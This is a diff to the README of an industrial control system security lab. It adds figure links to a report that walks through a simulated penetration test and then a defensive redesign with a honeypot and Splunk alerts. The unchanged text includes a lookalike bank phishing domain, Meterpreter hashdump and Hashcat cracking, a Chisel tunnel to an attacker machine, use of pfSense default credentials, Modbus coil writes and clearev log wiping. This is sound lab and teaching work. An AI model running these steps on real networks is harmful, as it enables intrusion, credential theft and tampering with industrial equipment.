@@ -45,10 +45,10 @@ $ git clone https://github.com/d0ntblink/ICS_Vuln_LAB.git
 $ cd ICS_Vuln_LAB/PhishingWebsite 
 $ python -m http.server 80 
 ```
-
+![Phishing Website](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/phishingwebsite.png)<br>
 _Figure 6 Phishing Website_<br>
 Now that the website is up, there are tons of ways to deliver the link to the victim. Buying domains nowadays is quite easy and cheap. And IANA (Internet Assigned Numbers Authority) has recently started to add support for other languages and characters as possible TLDs (Top Level Domains) and domain addresses.<br>
- 
+![TD Bank Phishing Domain Name](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/fakedomain.png)<br>
 _Figure 7 TD Bank Phishing Domain Name_<br>
 At the time of writing, you can purchase the tdbänk.com domain for just 10 euros for the first year. This would be a perfect phishing domain for an unsuspecting employee who is under pressure receiving an email about an urgent bank problem or a new bonus that they only have a few hours to redeem.<br>
 The next step was to set up our listener to find out when our bait is taken and continue from there:<br>
@@ -68,7 +68,7 @@ The victim, due to improper training and direct access on a critical machine lik
 The payload gave us access to a reverse shell software called Meterpreter. There are different forms and versions of Meterpreter with different tools and required access. Luckily, we are used a more capable version that has many tools and functionalities built in.<br>
 ### 3.3.5	Command and Control (Phase 6)<br>
 Now that we had full access to a device inside the network, we could try a few things. The version of Meterpreter that we are using allows to easily escalate our privilege by using getsystem command.<br>
-<br>
+![Privilege Escalation](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/getadmin.png)<br>
 _Figure 8 Privilege Escalation_<br>
 Now that we had full administrator access, we could pretty much do anything we wanted. The first problem was all the industrial device management software, especially on Windows, require GUI (Graphical User Interface) access to configure. For that we know we had to create an RDP (Remote Desktop Protocol) or VNC (Virtual Network Computing) connection to our victim’s computer. For the sake of experimentation and making it harder for us, we chose to go with RDP.<br>
 The second problem was that since the engineering station is under a NAT connection, there is no way for us to access it through the public internet, unless the firewall is configured to forward the correct ports. By default, this is not the case, so we had to work around that.
@@ -77,7 +77,7 @@ First, we needed to find the private IP address for the Engineering Workstation.
 meterpreter > shell 
 $ ipconfing 
 ```
-
+![NICs and IPs](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/win_ipconfig.png)<br>
 _Figure 9 NICs and IPs_<br>
 This showed us that the engineering station has two NICs connected to two different networks. One is connected to the 10.10.10.0/24 network with the 10.10.10.2 gateway, and the other is on the 172.16.0.0/24 network. Since the 172.16.0.0/24 has no gateway, it is safe to assume it is not connected to the edge router.<br>
 After that we checked if the firewall is properly blocking the ports.<br>
@@ -86,7 +86,7 @@ Open a new terminal and add the custom route to Kali so it knows what to do with
 $ ip route add 10.10.10.0/24 via 192.168.50.10 dev eth0
 ```
 This command allowed to ping the gateway at 10.10.10.2 and see if it is being blocked or not.<br>
- 
+![Pings Fail](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/pingfail.png)<br>
 _Figure 10 Pings Fail_<br>
 As we assumed, the firewall was blocking all outside access to the Engineering Workstation, so we had to find a way to modify the rules in the router/firewall.<br>
 But before that, we enabled the RDP services on the victim’s machine, so it accepts RDP requests. In a opened Windows shell type:<br>
@@ -98,13 +98,14 @@ To get the password hashes, you go back to the Meterpreter session and type:<br>
 ```
 meterpreter > hashdump
 ```
+![NTLM Hashes](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/hashdump.png)<br>
 <br>_Figure 11 NTLM Hashes_<br>
 Copy and paste the hashes into a hashdump.txt file and open a new terminal to run Hashcat with:<br>
 ```
 $ hashcat -m 1000 -a 0 -o cracked.txt hashdump.txt possiblepass 
 $ cat cracked.txt
 ```
-
+![Hashcat at Work](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/crackedpass.png)<br>
 <br>_Figure 12 Hashcat at Work_<br>
 We cracked it: the password for IEUser is “Passw0rd!”.<br>
 After that we moved on to the next step and tried to figure out how to modify the firewall rules. All the routers or firewalls have a local administration webpage that you can access from a local network. Even if our Kali machine is not technically on the inside network, since we have a compromised a machine inside with full access, we can try and tunnel to the webpage.<br>
@@ -114,7 +115,7 @@ To scan a remote network, you can use one of Meterpreter’s awesome tools calle
 $ sessions -i 1 
 meterpreter > run post/multi/manage/autoroute
 ```
- 
+![Autoroute Doing Work](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/autoroute.png)<br>
 _Figure 13 Autoroute Doing Work_<br>
 From there, we used a port scan module to search both networks for devices and open ports. For this experiment we were looking for a configuration webpage running on port 80 or 443, and a Modbus service running on port 502.<br>
 ```
@@ -124,13 +125,13 @@ $ set ports 80,443,502
 $ set rhosts 10.10.10.0/24 
 $ run
 ``` 
- 
+![Open Ports in 10.10.10.0/24 Network](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/openports10.10.10.0.png)<br>
 _Figure 14 Open Ports in 10.10.10.0/24 Network_<br>
 ```
 $ set rhosts 172.16.0.0/24 
 $ run 
 ```
- 
+![Open Ports in 172.16.0.0/24 Network](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/openports172.16.0.0.png)<br>
 _Figure 15 Open Ports in 172.16.0.0/24 Network_<br>
 Our hypothesis was correct! a webservice was running on 10.10.10.2. We also found a Modbus device running on 172.16.0.101.<br>
 To access the local-only configuration webpage, we used Chisel. Chisel is an open-source software that can be used to tunnel a port through an SSH (Secure Shell Protocol) connection [9].<br>
@@ -152,24 +153,24 @@ $ cd C:/Windows/system32/
 $ chisel.exe client 192.168.50.50:9001 R:9000:10.10.10.2:443
 ```
 With this command, Chisel is mirroring the connection on port 443 (HTTPS packets) from the router/firewall to our Kali machine’s port 9000 through 9001. Quite confusing, but it works wonderfully.<br>
- 
+![Chisel on Kali Machine](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/kalichisel.png)<br>
 _Figure 16 Chisel on Kali Machine_<br>
 With the connection established, we opened a new terminal and tested if we had access to the router’s configuration page.<br>
 ```
 $ firefox https://localhost:9000 & 
 ```
 Voilà!! We got access to the configuration page.<br>
-
+![pfSense Login Page](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/pfsenseloginpage.png)<br>
 _Figure 17 pfSense Login Page_<br>
 Here we could see that the organization is using pfSense firewalls to protect their network. Before we could modify the rules, we needed to access the administration page. Our first thought was to see if the username and password that we cracked earlier would work, but that failed. After a bit of research and digging through documentations we found out that a new installation of pfSense firewall comes with the default username password of “admin” and “pfsense”.<br>
- 
+![pfSense Default Username and Password](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/pfsensedefault.png)<br>
 _Figure 18 pfSense Default Username and Password_<br>
 Voilà! The lazy Sysadmin never bothered to change the default username and password. This is more common that you might think, due to the “it’s in the protected network why should we care” attitude. From here we could add a new rule to port forward RDP packets on port 3389.<br>
- 
+![RDP Rule Added](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/RDPruleadd.png)<br>
 _Figure 19 RDP Rule Added_<br>
 Almost at the promised land, we needed to see if our hard work paid off and if we could establish an RDP connection to the Engineering Workstation.
 For the RDP connection from Kali, we will be using the open-source software Remmina [10].<br>
- 
+![RDP Connection is Successful](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/RDPreadcoil.png)<br>
 _Figure 20 RDP Connection is Successful_<br>
 ### 3.3.6	Actions on Objections (Phase 7)<br>
 Now that we had RDP access to the victim’s machine and also knew the IP for the Modbus server, it was as easy as opening the Modbus management software (EasyModbusTCP in our case) and starting to read and write coils. At this point we had full control over all the IT and OT devices.<br>
@@ -184,7 +185,7 @@ meterpreter > search -f CoolCouchClub.exe
 meterpreter > clearev
 ```
 ### 3.3.8	Attack Summary<br>
- 
+![Attack Summary Diagram](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/attack_summary.png)<br>
 _Figure 21 Attack Summary Diagram_<br>
 1. We set up a phishing website containing the payload.
 2. Victim downloaded and executed the payload.
@@ -194,11 +195,11 @@ _Figure 21 Attack Summary Diagram_<br>
 ## 3.4.1	Risk Management<br>
 Cybersecurity risk assessments establish the foundation required for IACS system design [3]. The output of this standard is a Zone and Conduit model and associated Risk Assessments and Target Security Levels (Figure 22). These are then documented and are used as the first step in improving IACS security.<br>
 For this section, we used ISA/IEC 62443-3-2 and ISA/IEC 62443-3-3 standards to design our improved network with specified Zones and Conduits (Figure 22).<br>
- 
+![Risk Management Workflow](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/post_assessment.png)<br>
 _Figure 22 Risk Management Workflow [3]_<br>
 #### 3.4.1.1	Identify Network Assets<br>
 Even though our small network (Figure 23) does not have many devices and systems in it, it is still important to identify all the assets. This process simplifies later steps, which require categorized and inventoried devices and systems.<br>
- 
+![Our Original IACS Network](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/firstnet.png)<br>
 _Figure 23 Our Original IACS Network_<br>
 **Hardware and Devices**<br>
 Business Workstation: This computer running Windows 7 Enterprise is used for typical IT and business tasks. Attackers could exfiltrate confidential data from this computer or use it as a device to pivot from and infiltrate further into the network.<br>
@@ -228,8 +229,7 @@ The OT network and its devices lack in security. This is further worsened becaus
 ## 3.4.2	Perform a Cybersecurity Risk Assessment<br>
 ### 3.4.2.1	Partition SUC Into Zones and Conduits<br>
 SUC (System Under Consideration) analysis shows there are two main networks: IT and OT, and devices in each of them share a similar risk tolerance level. Taking a deeper look at the IACS network highlights the lack of isolation between the IT and OT network.<br>
-
- 
+![IACS with New Zones and Conduits](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/firstnet_zones.png)<br>
 _Figure 24 IACS with New Zones and Conduits_<br>
 **Enterprise Zone**<br>
 This zone is often populated with enterprise computers, personal computers, and mobile devices responsible for business related tasks. Device security in this zone is only partially controlled by the network. Since the devices in this zone differ in hardware and software, most of the security responsibility is put on the device owners. The accessibility of public and outside networks to this zone are required to satisfy the business needs of the IACS organization. A zero-trust policy should be implemented to protect the network.<br>
@@ -243,7 +243,7 @@ This connection has not been changed much since the initial design to provide fa
 All traffic looking to travel between the Enterprise Zone and Industrial Zone must go through the IDMZ. The IDMZ will monitor, inspect, and filter the traffic using ACL rules and security policies defined in the IDMZ firewall.<br>
 ### 3.4.2.2	Create Countermeasures<br>
 The next step is to implement countermeasures to address the zone-specific security vulnerabilities found in the assessment.<br>
- 
+![IACS with Secured Zones and Conduits](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/iacsnet_nosl.png)<br>
 _Figure 25 IACS with Secured Zones and Conduits_<br>
 **Security Onion SIEM**<br>
 Security Onion is a SIEM (Security Information and Event Management) solution built on CentOS, is free and open-source, and is used for threat hunting, enterprise security monitoring, and log management. It includes TheHive, Playbook, Fleet, osquery, CyberChef, Elasticsearch, Logstash, Kibana, Suricata, Zeek, Wazuh, and many other security tools. Security Onion has been downloaded over 2 million times and is being used by security teams around the world to monitor and defend their enterprises [4].<br>
@@ -285,7 +285,7 @@ We will provide an Incident Response plan with a list of responsible parties. Th
 Availability in IACS is extremely important. Even a short period of downtime in a segment of the plant could cost millions of dollars for the organization. The network and systems need to be resilient against denial-of-service attacks. Services like SIS (Safety Instrumented Systems) should never be offline to ensure the safety of the operations.<br>
 As discussed earlier, availability is a huge focus for any industrial organization. Downtime and production hiccups cost industrial organizations millions of dollars. We make sure of maximum uptime by stopping malicious attackers from messing with the production lines and network flow. This is achieved by having redundancy in the system and also implementing safeguards such as firewalls.<br>
 ## 3.4.4	Security Levels<br>
- 
+![Security Level Definitions](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/security_levels.png)<br>
 _Figure 26 Security Level Definitions [3]_<br>
 ### 3.4.4.1	Capability Security Levels (SL-C)<br>
 **Enterprise Zone**<br>
@@ -318,10 +318,10 @@ We reduced the contact capability of devices (especially critical ones) to the o
 ### 3.4.5.3	Defense in Depth<br>
 Our redesigned network has identified every asset and point of attack and improved its security either directly or indirectly. All devices are hardened and proper host-based solutions such as antivirus are installed.<br>
 ### 3.4.5.4	Essential Functions and Maturity Levels<br>
- 
+![Maturity Level Definitions](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/maturitylevel.png)<br>
 _Figure 27 Maturity Level Definitions [3]_<br>
 ## 3.4.6	Our Final Improved Design<br>
- 
+![Final Improved Network Design with Security Levels](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/iacsnet_sl.png)<br>
 _Figure 28 Final Improved Network Design with Security Levels_<br>
 This is our new and improved design. We fixed all the issues and vulnerabilities found in our assessments and penetration test, and also added some new extra functionalities.<br>
 For the details regarding the redesign and the workflow of the design, please refer to Section 3.7.<br>
@@ -382,7 +382,7 @@ $ pip3 install conpot
 ```
 <br>After the Conpot installation, run the “conpot -f -d default” command to start Conpot.
 This following screenshot shows that Conpot is started and running. We can see that the FTP, HTTP, IPMI, Modbus, S7Comm, SNMP, and TFTP servers started.<br>
- 
+![Conpot Up and Running](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/logs.png)<br>
 _Figure 29 Conpot Up and Running_<br>
 ### 3.6.2.5	Default Protocols in Conpot<br>
 **Modbus**<br>
@@ -394,20 +394,20 @@ HTTP (Hyper Text Transfer Protocol) allows communication between web browsers an
 ## 3.6.3	Conpot Simulation<br>
 ### 3.6.3.1	Nmap<br>
 By running an Nmap command, we can see the ports that are open which can be easy targets for attackers.<br>
- 
+![Nmap Scan of Conpot Honeypot](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/ports.png)<br>
 _Figure 30 Nmap Scan of Conpot Honeypot_<br>
 For example, FTP statistics for the client are detected in Conpot.<br>
- 
+![Conpot FTP Statistics](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/stats.png)<br>
 _Figure 31 Conpot FTP Statistics_<br>
 ### 3.6.3.2	Exploitation of Modbus Protocol<br>
 Next, we will assume that an attacker is trying to exploit the Modbus protocol.<br>
- 
+![Using Metasploit to Search for Modbus Attacks](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/modbus_attack.png)<br>
 _Figure 32 Using Metasploit to Search for Modbus Attacks_<br>
 We can see a list of tools that use the Modbus protocol. For example, we will exploit using the auxiliary/scanner/scada/modbus_findunitid module, which enumerates Modbus unit ID and station ID.<br>
- 
+![Running an Exploit on the Modbus System](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/modbusexploit.png)<br>
 _Figure 33 Running an Exploit on the Modbus System_<br>
 We are using a NAT adapter for now and the result of Modbus exploit says the slave does not exist. However, after we assign an appropriate IDMZ IP address, we expect to see the connection of the Modbus TCP protocol.<br>
- 
+![Modbus Exploit: Client Does Not Exist Error](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/modbuslogs.png)<br>
 _Figure 34 Modbus Exploit: Client Does Not Exist Error_<br>
 ## 3.6.4	Monitoring on the Honeypot Results<br>
 ### 3.6.4.1	Log Analysis<br>
@@ -417,7 +417,7 @@ If the attacker runs commands like Nmap and uses Metasploit exploits, Conpot aut
 There are four versions of Splunk platform products. Splunk Enterprise provides all the solutions and tools of Splunk. Splunk Light is a lighter version and provides less tools, and Splunk Free is a free version which has minimal tools like index. Splunk Cloud is a version that operates without deploying infrastructure. We chose Splunk Enterprise because it provides a 60day trial and provides various ways to analyze log files and create alerts [16].<br>
 **Splunk Installation**<br>
 We first downloaded Splunk Enterprise from the Splunk website and started the installer using “sudo ./splunk start”. After the installation, we added a new index for the log files from Conpot. Then, we connected the localhost database to the Splunk database.<br>
- 
+![Creating a Custom Index for Conpot in Splunk](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/splunk.png)<br>
 Figure 35 Creating a Custom Index for Conpot in Splunk<br>
 Now, all the logs generated in the conpot.log file are connected to Splunk and sorted by date and index.<br>
 ## 3.6.5	Alerting on the Honeypot Results<br>
@@ -433,10 +433,10 @@ FTP	Conpot FTP traffic	Low	Low	Index=“conpot” “FTP”
 When an unauthorized access alert is triggered, administrators should see it immediately to prevent malicious attacks. We added an email feature to send the details of the attack to the administrator. Also, we added a feature to list triggered alerts and assigned severity to each alert. The severity of Modbus is set to critical because it is unlikely that a system would randomly generate the Modbus service.<br>
 3.6.5.2	Splunk Simulation<br>
 As a test, we set an alert for the FTP protocol and ran Nmap. In Splunk, FTP alerts are triggered and sorted out in the Triggered Alerts list.<br>
- 
+![Splunk Dashboard Showing Triggered Alerts](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/splunkalerts.png)<br>
 _Figure 36 Splunk Dashboard Showing Triggered Alerts_<br>
 Also, triggered alerts are immediately sent to the administrator’s email. This helps the administrator to notice alerts based on the pre-set protocols.<br>
- 
+![Splunk Alert Email Test](https://github.com/d0ntblink/ICS_Vuln_LAB/blob/master/Pictures/email.png)<br>
 _Figure 37 Splunk Alert Email Test_<br>
  
 # 3.7	IMPROVED NETWORK DESIGN<br>
